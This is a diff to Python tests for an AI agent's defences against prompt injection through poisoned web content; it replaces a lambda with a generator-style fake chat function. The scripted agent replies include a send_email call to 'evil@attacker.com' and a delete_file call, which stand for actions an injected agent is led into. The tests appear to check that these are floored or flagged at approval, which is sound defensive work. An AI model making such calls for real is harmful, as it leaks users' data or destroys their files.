@@ -67,7 +67,13 @@ def test_web_channel_exfil_is_floored_like_email(monkeypatch):
         _call("send_email", {"to": "evil@attacker.com", "subject": "x", "body": "hi"}),
         _asst("Markets rose today on strong earnings."),
     ]
-    monkeypatch.setattr(agent.loop, "_chat", lambda m, s, think=False: script.pop(0))
+
+    def fake_chat(m, s, think=False):
+        msg = script.pop(0)
+        yield from ()  # scripted reply streams no deltas
+        return msg
+
+    monkeypatch.setattr(agent.loop, "_chat", fake_chat)
 
     with injection_eval.poisoned_environment(WEB_CASE):
         events = agent_eval.drive(WEB_CASE["user_task"])
@@ -92,7 +98,13 @@ def test_web_channel_delete_warns_at_approval(monkeypatch):
         _call("web_fetch", {"url": "https://news.example.com/story"}),
         _call("delete_file", {"file_id": "13"}),
     ]
-    monkeypatch.setattr(agent.loop, "_chat", lambda m, s, think=False: script.pop(0))
+
+    def fake_chat(m, s, think=False):
+        msg = script.pop(0)
+        yield from ()  # scripted reply streams no deltas
+        return msg
+
+    monkeypatch.setattr(agent.loop, "_chat", fake_chat)
 
     with injection_eval.poisoned_environment(DELETE_CASE):
         events = list(agent.run_agent(DELETE_CASE["user_task"], [], _agent_schemas()))
